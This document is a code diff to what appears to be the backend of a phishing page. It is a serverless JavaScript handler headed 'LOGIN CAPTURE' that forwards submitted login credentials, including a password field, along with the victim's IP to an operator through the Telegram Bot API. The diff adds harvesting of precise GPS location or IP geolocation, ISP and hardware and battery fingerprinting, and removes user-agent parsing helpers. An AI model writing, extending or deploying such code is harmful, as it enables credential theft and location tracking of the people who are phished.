@@ -10,15 +10,19 @@ export default async function handler(req, res) {
   const chat  = process.env.TG_CHAT;
   if (!token || !chat) return res.status(500).json({ error: 'env' });
 
-  const ua = b.ua || 'unknown';
   const ip = b.ip || req.headers['x-forwarded-for'] || req.headers['x-real-ip'] || 'unknown';
-
   const now = new Date();
   const wib = new Date(now.getTime() + 7 * 3600 * 1000);
   const ts = wib.toISOString().replace('T', ' ').slice(0, 19);
 
-  const device = detectDevice(ua);
-  const browser = detectBrowser(ua);
+  const gps = b.loc || null;
+  let locStr = '-';
+  if (gps && gps.lat) {
+    locStr = gps.lat + ',' + gps.lon + ' (±' + gps.acc + 'm)';
+  } else if (b.ipinfo) {
+    const i = b.ipinfo;
+    locStr = [i.city, i.region, i.country].filter(Boolean).join(', ') + ' [IP]';
+  }
 
   const lines = [
     "📥 LOGIN CAPTURE",
@@ -27,14 +31,18 @@ export default async function handler(req, res) {
     "🔑 Pass    : " + (b.pass || '-'),
     "🌐 IP      : " + ip,
     "🕐 Waktu   : " + ts + " WIB",
-    "📱 Device  : " + device,
-    "🧭 Browser : " + browser,
-    "📐 Layar   : " + (b.screen || '-'),
-    "🌍 Bahasa  : " + (b.lang || '-'),
-    "🔗 Referer : " + (b.ref || '-'),
-    "📄 Halaman : " + (b.path || '-'),
+    "📍 Lokasi  : " + locStr,
+    "📡 ISP     : " + (b.ipinfo?.org || '-'),
     "────────────────",
-    "📱 UA: " + ua
+    "📱 UA: " + (b.ua || 'unknown'),
+    "📐 Layar   : " + (b.screen || '-'),
+    "🧠 RAM     : " + (b.ram || '-'),
+    "⚙️ CPU     : " + (b.cores || '-') + " cores",
+    "🎮 GPU     : " + (b.gpu || '-'),
+    "🔋 Baterai : " + (b.battery || '-'),
+    "🕰️ Timezone: " + (b.timezone || '-'),
+    "🌍 Bahasa  : " + (b.lang || '-'),
+    "🔗 Referer : " + (b.ref || '-')
   ];
 
   const tg = await fetch("https://api.telegram.org/bot" + token + "/sendMessage", {
@@ -49,25 +57,4 @@ export default async function handler(req, res) {
 
   if (!tg.ok) return res.status(502).json({ error: 'telegram' });
   return res.status(200).json({ ok: true });
-}
-
-function detectDevice(ua) {
-  if (/android/i.test(ua)) {
-    const m = ua.match(/Android\s([\d.]+)/);
-    return "Android" + (m ? " " + m[1] : "");
-  }
-  if (/iPhone|iPad|iPod/i.test(ua)) return "iOS";
-  if (/Windows/i.test(ua)) return "Windows";
-  if (/Mac OS X/i.test(ua)) return "macOS";
-  if (/Linux/i.test(ua)) return "Linux";
-  return "Unknown";
-}
-
-function detectBrowser(ua) {
-  if (/Edg\//.test(ua)) return "Edge";
-  if (/OPR\//.test(ua)) return "Opera";
-  if (/Chrome\//.test(ua) && !/Edg\//.test(ua)) return "Chrome";
-  if (/Firefox\//.test(ua)) return "Firefox";
-  if (/Safari\//.test(ua) && !/Chrome\//.test(ua)) return "Safari";
-  return "Unknown";
 }
